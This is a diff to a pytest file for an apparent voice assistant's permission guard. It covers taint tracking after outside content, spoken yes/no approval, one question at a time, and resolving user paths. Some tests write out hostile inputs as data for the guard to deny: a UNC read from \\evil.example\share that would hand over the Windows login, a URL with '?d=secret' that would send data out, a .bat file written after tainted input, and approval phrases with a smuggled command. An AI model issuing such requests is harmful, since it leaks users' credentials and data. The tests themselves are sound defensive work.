@@ -1,12 +1,13 @@
 import asyncio
 import os
+from types import SimpleNamespace
 
 import pytest
 from conftest import run
 
 from jarvis.bus import ActionError, Context, Denied, Tier
 from jarvis.config import ROOT, redact
-from jarvis.guard import is_protected, is_sensitive, write_risk
+from jarvis.guard import is_protected, is_sensitive, question, write_risk
 
 
 def test_protected_and_sensitive_paths(tmp_path):
@@ -41,19 +42,33 @@ def test_destructive_needs_approval_and_runs_once(make, tmp_path):
     run(go())
 
 
-def test_low_risk_is_automatic_until_outside_content_is_read(make, tmp_path):
+def test_low_risk_is_automatic_but_data_cannot_leave_after_outside_content(make, tmp_path):
     async def go():
         async with make() as h:
             await h.run("file_create", path=str(tmp_path / "a.txt"))
             assert not h.seen("confirm")
             ctx = Context(tainted=True)
-            with pytest.raises(Denied):
-                await h.app.bus.request("file_create", {"path": str(tmp_path / "b.txt")}, ctx=ctx)
+            await h.app.bus.request("file_create", {"path": str(tmp_path / "b.txt")}, ctx=ctx)
+            assert not h.seen("confirm")
+            with pytest.raises(Denied):  # a program is never written without a yes
+                await h.app.bus.request("file_create", {"path": str(tmp_path / "b.bat")}, ctx=ctx)
+            with pytest.raises(Denied):  # opening a network share would hand over the Windows login
+                await h.app.bus.request("file_read", {"path": r"\\evil.example\share\a.txt"}, ctx=ctx)
             with pytest.raises(Denied):  # a new address after reading outside text could leak data
                 await h.app.bus.request("web_read", {"url": "https://example.com/?d=secret"}, ctx=ctx)
-            await h.app.bus.request("reminder_add", {"text": "stretch", "in_minutes": 5}, ctx=ctx)
+            with pytest.raises(Denied):  # after a no, anything else that changes something has to ask as well
+                await h.app.bus.request("reminder_add", {"text": "stretch", "in_minutes": 5}, ctx=ctx)
+            before = len(h.seen("confirm"))
+            await h.app.bus.request("reminder_add", {"text": "stretch", "in_minutes": 5}, ctx=Context(tainted=True))
+            assert len(h.seen("confirm")) == before  # a new request starts fresh
 
     run(go())
+
+
+def test_spoken_questions_name_the_file_and_not_the_path():
+    spec = SimpleNamespace(name="file_delete", desc="Delete a file or folder (goes to the Recycle Bin)")
+    assert question(spec, {"path": r"C:\Users\x\Downloads\old report.pdf"}) == "Delete a file or folder: old report.pdf in Downloads"
+    assert question(spec, {"path": "C:/"}) == "Delete a file or folder: C drive"
 
 
 def test_no_answer_means_no(make):
@@ -66,16 +81,27 @@ def test_no_answer_means_no(make):
     run(go())
 
 
-def test_voice_needs_the_word_confirm_for_destructive(make):
+def test_actions_ticked_ask_first_always_ask(make, tmp_path):
+    async def go():
+        async with make() as h:
+            h.app.cfg["permissions"]["ask_first"] = ["file_create"]
+            with pytest.raises(Denied):
+                await h.run("file_create", path=str(tmp_path / "a.txt"))
+
+    run(go())
+
+
+def test_a_spoken_yes_approves_but_an_echo_of_the_prompt_does_not(make):
     async def go():
         async with make() as h:
             h.approve = None
             task = asyncio.create_task(h.run("powershell_run", command="echo approved-by-voice"))
             while not h.app.guard.pending:
                 await asyncio.sleep(0.01)
-            assert not h.app.guard.answer_text("yes", voice=True)
-            assert not h.app.guard.answer_text("To approve, say confirm. Otherwise, say no.", voice=True)
-            assert h.app.guard.answer_text("Confirm.", voice=True)
+            prompt = h.seen("confirm")[-1]["question"] + ". Yes or no?"
+            for overheard in (prompt, "yes or no", "what did you say", "yes but first open notepad"):
+                assert not h.app.guard.answer_text(overheard), overheard
+            assert h.app.guard.answer_text("Yes, please, Jarvis.")
             assert "approved-by-voice" in await task
 
     run(go())
@@ -109,21 +135,23 @@ def test_kill_switch_cancels_work_and_blocks_more(make):
     run(go())
 
 
-def test_only_one_confirmation_and_no_action_slips_past_it(make, tmp_path):
+def test_only_one_question_at_a_time(make, tmp_path):
     async def go():
         async with make() as h:
             h.approve = None
             a = asyncio.create_task(h.run("powershell_run", command="echo one"))
             while not h.app.guard.pending:
                 await asyncio.sleep(0.01)
-            b = asyncio.create_task(h.run("file_create", path=str(tmp_path / "c.txt")))  # normally automatic
-            await asyncio.sleep(0.2)
-            assert not b.done() and not (tmp_path / "c.txt").exists()
-            for cid in list(h.app.guard.pending):
-                h.app.guard.answer(cid, False)
+            b = asyncio.create_task(h.run("powershell_run", command="echo two"))
+            await h.run("file_create", path=str(tmp_path / "c.txt"))  # needs no yes, so it does not wait for one
+            assert len(h.app.guard.pending) == len(h.seen("confirm")) == 1
+            h.app.guard.answer(next(iter(h.app.guard.pending)), False)
             with pytest.raises(Denied):
                 await a
-            await b
+            while len(h.seen("confirm")) < 2:
+                await asyncio.sleep(0.01)
+            h.app.guard.answer(next(iter(h.app.guard.pending)), True)
+            assert "two" in await b
 
     run(go())
 
@@ -140,3 +168,26 @@ def test_secrets_are_redacted(make):
             assert fake not in await h.run("memory_recall", query="key")
 
     run(go())
+
+
+def test_everyday_yes_and_no_are_understood_and_anything_else_is_not(make):
+    async def go():
+        async with make() as h:
+            for words, verdict in (("Yeah, go ahead.", True), ("Go for it!", True), ("Jarvis, yes please", True), ("No, don't.", False),
+                                   ("Not now.", False), ("yes but not that one", None), ("go ahead and open notepad", None)):
+                future = asyncio.get_running_loop().create_future()
+                h.app.guard.pending = {"x": (future, Tier.DESTRUCTIVE)}
+                assert h.app.guard.answer_text(words) is (verdict is not None), words
+                assert (future.result() if future.done() else None) is verdict, words
+            h.app.guard.pending = {}
+    run(go())
+
+
+def test_a_guessed_user_name_still_means_this_user():
+    from jarvis.agents.files import known_folder, resolve
+    home = os.path.expanduser("~")
+    users = os.path.dirname(home)
+    assert resolve(users + "\\NOBODY_HERE\\Desktop\\rain.txt") == os.path.join(known_folder("Desktop"), "rain.txt")
+    assert resolve(users + "\\NOBODY_HERE\\stuff\\a.txt") == os.path.join(home, "stuff", "a.txt")
+    assert resolve(users + "\\Public\\x") == users + "\\Public\\x" and resolve(home + "\\x") == home + "\\x"
+    assert resolve(users) == users
